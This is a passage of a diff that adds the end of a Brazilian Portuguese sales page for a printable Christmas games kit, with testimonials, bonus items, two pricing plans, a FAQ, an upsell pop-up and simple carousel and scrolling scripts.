+      <div class="step"><div class="n">3</div><h3>Chame a família</h3><p>Distribua as folhas e as canetas e leia a regra em voz alta. A primeira rodada começa ali.</p></div>
+    </div>
+  </div>
+</section>
+
+<!-- ================= DEPOIMENTOS ================= -->
+<section class="red-bg proof center" id="depoimentos">
+  <div class="wrap">
+    <p class="eyebrow">Do outro lado do WhatsApp</p>
+    <h2>Quem já usou está contando como foi</h2>
+    <p class="sub">Mensagens de famílias que já imprimiram o kit e jogaram juntas.</p>
+    <div class="dep-car">
+      <button class="dep-btn dep-prev" type="button" aria-label="Depoimento anterior">‹</button>
+      <div class="dep-row" id="depRow">
+        <img src="img/depoimentos/wpp-1.webp" alt="Depoimento da cliente Patrícia no WhatsApp" loading="lazy" width="440">
+        <img src="img/depoimentos/wpp-2.webp" alt="Depoimento da cliente Juliana no WhatsApp" loading="lazy" width="440">
+        <img src="img/depoimentos/wpp-3.webp" alt="Depoimento da cliente Renata no WhatsApp" loading="lazy" width="440">
+        <img src="img/depoimentos/wpp-4.webp" alt="Depoimento de cliente no WhatsApp" loading="lazy" width="440">
+      </div>
+      <button class="dep-btn dep-next" type="button" aria-label="Próximo depoimento">›</button>
+    </div>
+    <div class="dep-dots" id="depDots"></div>
+  </div>
+</section>
+<style>
+.dep-car{position:relative;margin-top:22px}
+.dep-row{display:flex;gap:16px;overflow-x:auto;scroll-snap-type:x mandatory;padding:6px 4px 14px;scrollbar-width:none;-webkit-overflow-scrolling:touch}
+.dep-row::-webkit-scrollbar{display:none}
+.dep-row img{flex:0 0 82%;max-width:320px;height:auto;border-radius:16px;scroll-snap-align:center;box-shadow:0 8px 24px rgba(0,0,0,.25);background:#fff}
+@media(min-width:700px){.dep-row img{flex:0 0 calc((100% - 32px)/3);max-width:none}}
+.dep-btn{position:absolute;top:50%;transform:translateY(-50%);z-index:2;width:44px;height:44px;border-radius:50%;border:0;background:#fff;color:#b3121f;font-size:30px;line-height:40px;font-weight:700;cursor:pointer;box-shadow:0 4px 14px rgba(0,0,0,.3)}
+.dep-prev{left:-6px}.dep-next{right:-6px}
+.dep-dots{display:flex;justify-content:center;gap:8px;margin-top:6px}
+.dep-dots button{width:9px;height:9px;border-radius:50%;border:0;padding:0;background:rgba(255,255,255,.45);cursor:pointer;transition:width .2s}
+.dep-dots button.on{background:#fff;width:22px;border-radius:6px}
+#depoimentos .dep-row img{width:auto;flex:0 0 78%;max-width:300px}
+@media(min-width:700px){#depoimentos .dep-row img{flex:0 0 calc((100% - 32px)/3);max-width:300px}#depoimentos .dep-row{justify-content:flex-start}}
+</style>
+<script>
+(function(){var r=document.getElementById('depRow');if(!r)return;var im=r.querySelectorAll('img'),d=document.getElementById('depDots'),i=0,tm;
+for(var k=0;k<im.length;k++){var b=document.createElement('button');b.type='button';b.setAttribute('aria-label','Depoimento '+(k+1));(function(k){b.onclick=function(){go(k);rs()}})(k);d.appendChild(b)}
+function pos(n){return im[n].offsetLeft-r.offsetLeft-(r.clientWidth-im[n].clientWidth)/2}
+function go(n){i=(n+im.length)%im.length;var max=r.scrollWidth-r.clientWidth;if(pos(i)>max+4&&n>i)i=0;r.scrollTo({left:Math.max(0,Math.min(pos(i),max)),behavior:'smooth'});mark()}
+function mark(){var bs=d.children;for(var k=0;k<bs.length;k++)bs[k].className=k===i?'on':''}
+function rs(){clearInterval(tm);tm=setInterval(function(){var max=r.scrollWidth-r.clientWidth;if(r.scrollLeft>=max-4)go(0);else go(i+1)},3500)}
+document.querySelector('.dep-prev').onclick=function(){go(i-1);rs()};
+document.querySelector('.dep-next').onclick=function(){var max=r.scrollWidth-r.clientWidth;if(r.scrollLeft>=max-4)go(0);else go(i+1);rs()};
+var st;r.addEventListener('scroll',function(){clearTimeout(st);st=setTimeout(function(){var c=r.scrollLeft+r.clientWidth/2,b=0,bd=1e9;for(var k=0;k<im.length;k++){var m=im[k].offsetLeft-r.offsetLeft+im[k].clientWidth/2,dd=Math.abs(m-c);if(dd<bd){bd=dd;b=k}}i=b;mark()},150)});
+r.addEventListener('touchstart',function(){clearInterval(tm)},{passive:true});r.addEventListener('touchend',rs,{passive:true});
+mark();rs()})();
+</script>
+
+<!-- ================= BÔNUS EMPILHADOS ================= -->
+<section class="bonusstack center" id="bonus">
+  <div class="wrap narrow">
+    <span class="eyebrow" style="color:var(--red)">Só no Kit Completo</span>
+    <h2>4 bônus que acompanham o seu kit</h2>
+    <p class="sub">Esses itens já vêm inclusos, sem custo a mais, quando você garante o Kit Completo.</p>
+    <ul class="bonus-list">
+      <li><span class="b-nome">🖼️ Mais de 30 Plaquinhas para Fotos</span><span class="b-valor"><s>de R$ 27</s> <b>GRÁTIS</b></span></li>
+      <li><span class="b-nome">🎗️ Faixa decorativa "Feliz Natal"</span><span class="b-valor"><s>de R$ 47</s> <b>GRÁTIS</b></span></li>
+      <li><span class="b-nome">🎅 6 Personagens de Natal de Molinha de Papel</span><span class="b-valor"><s>de R$ 67</s> <b>GRÁTIS</b></span></li>
+      <li><span class="b-nome">✂️ 15 Enfeites de Papel para Montar e Pendurar</span><span class="b-valor"><s>de R$ 97</s> <b>GRÁTIS</b></span></li>
+    </ul>
+    <div class="bonus-total"><span>Valor total em bônus</span><strong>R$ 238,00</strong></div>
+    <div class="bonus-hoje"><span>Hoje, no Kit Completo, esses bônus saem por</span><strong>GRÁTIS</strong></div>
+    <a class="btn" href="#pacotes">Quero o Kit Completo com todos os bônus</a>
+  </div>
+</section>
+
+<!-- ================= PACOTES ================= -->
+<section class="pricing center" id="pacotes">
+  <div class="wrap">
+    <span class="eyebrow" style="color:var(--red)">Imprima, reúna e brinque</span>
+    <h2>Escolha o seu kit de Natal</h2>
+    <p class="sub">Dois pacotes digitais. Pagamento único. Entrega imediata no WhatsApp.</p>
+    <div class="plans">
+      <div class="plan">
+        <h3>Kit Natal</h3>
+        <p class="desc">Mais de 100 jogos de Natal para reunir a família depois da ceia.</p>
+        <div class="price"><span class="cur">R$</span><span class="val">9,90</span><span class="once">pagamento único</span></div>
+        <a class="btn" href="#" data-open-upsell>Quero os jogos</a>
+        <details class="inclui">
+          <summary>Ver o que inclui</summary>
+          <ul>
+            <li>Mais de 100 jogos de Natal</li>
+            <li>Gabarito dos jogos</li>
+            <li>PDF em A4 e Carta</li>
+            <li>Entrega no WhatsApp</li>
+          </ul>
+        </details>
+      </div>
+      <div class="plan best">
+        <div class="tag">⭐ O mais escolhido</div>
+        <h3>Kit Natal Completo</h3>
+        <p class="desc">Todos os jogos + artesanatos de molinha, enfeites e plaquinhas para fotos.</p>
+        <div class="price"><span class="cur">R$</span><span class="val">27,90</span><span class="once">pagamento único</span></div>
+        <a class="btn" href="https://pay.wiapy.com/Dwy5LS53di">Quero o Completo</a>
+        <details class="inclui">
+          <summary>Ver o que inclui</summary>
+          <ul>
+            <li>Tudo do Kit Natal, com mais de 100 jogos</li>
+            <li>Mais de 30 plaquinhas para fotos <em>BÔNUS</em></li>
+            <li>Faixa decorativa "Feliz Natal" <em>BÔNUS</em></li>
+            <li>6 personagens de Natal com molinha de papel</li>
+            <li>15 enfeites de papel para montar e pendurar</li>
+            <li>PDF em A4 e Carta · Entrega no WhatsApp</li>
+          </ul>
+        </details>
+      </div>
+    </div>
+    <div class="garantia">
+      <div class="garantia-ico">🛡️</div>
+      <div>
+        <strong>Garantia de 7 dias</strong>
+        <p>Baixe os arquivos, imprima e teste os jogos com a família. Se não gostar, é só pedir reembolso em até 7 dias — sem perguntas.</p>
+      </div>
+    </div>
+    <p class="fine">Produto digital para imprimir. Nenhum produto físico será enviado. Impressão e materiais de montagem não incluídos.</p>
+  </div>
+</section>
+
+<!-- ================= FAQ ================= -->
+<section class="faq center">
+  <div class="wrap">
+    <span class="eyebrow" style="color:var(--green)">Antes de chamar a família para jogar…</span>
+    <h2>Perguntas frequentes</h2>
+    <details><summary>Como e quando eu recebo o material?</summary><p>Logo após a confirmação do pagamento, os PDFs são enviados para o WhatsApp informado na compra. No Pix, costuma chegar em poucos minutos.</p></details>
+    <details><summary>Os jogos são só para crianças?</summary><p>Não. Tem jogos para crianças, adolescentes e adultos. Dá para montar uma noite inteira com a família toda.</p></details>
+    <details><summary>Preciso imprimir o pacote inteiro?</summary><p>Não. Escolha os jogos que combinam com a sua festa e imprima só essas páginas.</p></details>
+    <details><summary>E se eu não tiver impressora?</summary><p>Envie o PDF para uma gráfica ou papelaria e peça a impressão das páginas escolhidas.</p></details>
+    <details><summary>Preciso comprar materiais extras?</summary><p>A maioria dos jogos usa só papel e caneta. Alguns pedem um dado ou uma tesoura para recortar.</p></details>
+    <details><summary>Qual é a diferença entre os dois pacotes?</summary><p>O Kit Natal tem os mais de 100 jogos e o gabarito. O Completo inclui tudo isso e mais os bônus de 30 plaquinhas para fotos e faixa decorativa, 6 personagens com molinha de papel e 15 enfeites para montar e pendurar.</p></details>
+    <details><summary>Vou receber algo pelos Correios? Tem mensalidade?</summary><p>Não. É um produto 100% digital, com pagamento único. O arquivo fica com você.</p></details>
+  </div>
+</section>
+
+<!-- ================= FINAL ================= -->
+<section class="red-bg final">
+  <div class="wrap">
+    <span class="eyebrow">A próxima rodada pode ser na sua casa</span>
+    <div class="quote">“Quem topa brincar?”</div>
+    <p>Deixe os jogos separados e faça o convite. O kit cuida das ideias, e vocês aproveitam o tempo juntos.</p>
+    <a class="btn" href="#pacotes">Escolher meu kit de Natal</a>
+    <p class="meta">A partir de R$ 9,90 · Pagamento único · Entrega pelo WhatsApp</p>
+  </div>
+</section>
+
+<footer>Kit Natal em Família · Produto digital para impressão</footer>
+
+<!-- ================= POP-UP R$ 17,90 ================= -->
+<div class="modal" id="upsell" role="dialog" aria-modal="true" aria-labelledby="upsell-title">
+  <div class="box">
+    <button class="close" aria-label="Fechar" data-close>×</button>
+    <div class="wait">Espera! Oferta só agora</div>
+    <h3 id="upsell-title">Leve o Kit Completo por só R$&nbsp;17,90</h3>
+    <p>Por <strong>R$ 8 a mais</strong>, você leva tudo do Completo, que custa R$ 27,90 fora deste aviso:</p>
+    <ul>
+      <li>Mais de 100 jogos de Natal</li>
+      <li><strong>6 personagens com molinha de papel</strong></li>
+      <li><strong>15 enfeites para montar e pendurar</strong></li>
+      <li>Bônus: +30 plaquinhas para fotos e faixa "Feliz Natal"</li>
+    </ul>
+    <div class="old">de R$ 27,90</div>
+    <div class="new">R$ 17,90</div>
+    <a class="btn" href="https://pay.wiapy.com/IQisX0DQ4">Sim, quero o Completo por R$&nbsp;17,90</a>
+    <a class="no" href="https://pay.wiapy.com/yUAU2_b9vM">Não, quero só o Kit Natal por R$ 9,90</a>
+  </div>
+</div>
+
+<script>
+  // Carrossel de prévias
+  document.querySelectorAll('[data-carousel]').forEach(function(root){
+    var track=root.querySelector('.track'), slides=track.children, n=slides.length, i=0;
+    var count=root.querySelector('.count'), dotsEl=root.querySelector('.dots'), timer;
+    if(dotsEl){ for(var k=0;k<n;k++){ var b=document.createElement('button'); b.setAttribute('aria-label','Ir para '+(k+1)); (function(k){b.onclick=function(){manual(k);};})(k); dotsEl.appendChild(b);} }
+    var th=root.hasAttribute('data-carousel')?document.querySelector('[data-thumbs]'):null, cap=th?document.querySelector('[data-caption-out]'):null;
+    if(th){ [].forEach.call(slides,function(s,k){ var b=document.createElement('button'); b.setAttribute('aria-label','Ver imagem '+(k+1)); b.innerHTML='<img src="'+s.querySelector('img').getAttribute('src')+'" alt="">'; b.onclick=function(){manual(k);}; th.appendChild(b); }); }
+    function pad(x){return (x<10?'0':'')+x;}
+    function go(k){ i=(k+n)%n; track.style.transform='translateX('+(-100*i)+'%)';
+      if(count) count.textContent=pad(i+1)+' / '+pad(n);
+      if(th) [].forEach.call(th.children,function(d,j){d.classList.toggle('on',j===i);});
+      if(cap) cap.textContent=slides[i].getAttribute('data-caption');
+      if(dotsEl) [].forEach.call(dotsEl.children,function(d,j){d.classList.toggle('on',j===i);});
+      clearInterval(timer); if(auto) timer=setInterval(function(){go(i+1);},15000); }
+    var auto=true; function manual(k){ auto=false; go(k); } // 15 s por imagem; ao clicar, o carrossel para de passar sozinho
+    root.querySelector('.prev').onclick=function(){manual(i-1);};
+    root.querySelector('.next').onclick=function(){manual(i+1);};
+    var x0=null; root.addEventListener('touchstart',function(e){x0=e.touches[0].clientX;},{passive:true});
+    root.addEventListener('touchend',function(e){ if(x0===null)return; var dx=e.changedTouches[0].clientX-x0; if(Math.abs(dx)>40) manual(i+(dx<0?1:-1)); x0=null; });
+    go(0);
+  });
+
+  // Pop-up: abre ao clicar no Kit Natal (R$ 9,90)
+  var modal=document.getElementById('upsell');
+  document.querySelectorAll('[data-open-upsell]').forEach(function(a){
+    a.addEventListener('click',function(e){ e.preventDefault(); modal.classList.add('open'); });
+  });
+  modal.addEventListener('click',function(e){ if(e.target===modal||e.target.hasAttribute('data-close')) modal.classList.remove('open'); });
+  document.addEventListener('keydown',function(e){ if(e.key==='Escape') modal.classList.remove('open'); });
+</script>
+<script>
+/* Botões "#pacotes": rola até o título dos planos, para os dois planos ficarem na tela; corrige se a página mudar de altura no caminho. */
+(function(){
+  function alvo(){var s=document.getElementById('pacotes');var t=s&&(s.querySelector('h2')||s);return t?t.getBoundingClientRect().top+window.pageYOffset-14:0;}
+  document.querySelectorAll('a[href="#pacotes"]').forEach(function(a){
+    a.addEventListener('click',function(e){
+      e.preventDefault();
+      window.scrollTo({top:alvo(),behavior:'smooth'});
+      setTimeout(function(){var y=alvo();if(Math.abs(window.pageYOffset-y)>8)window.scrollTo({top:y,behavior:'smooth'});},900);
+      if(history.replaceState)history.replaceState(null,'','#pacotes');
+    });
+  });
+})();
+</script>
+</body>
+</html>
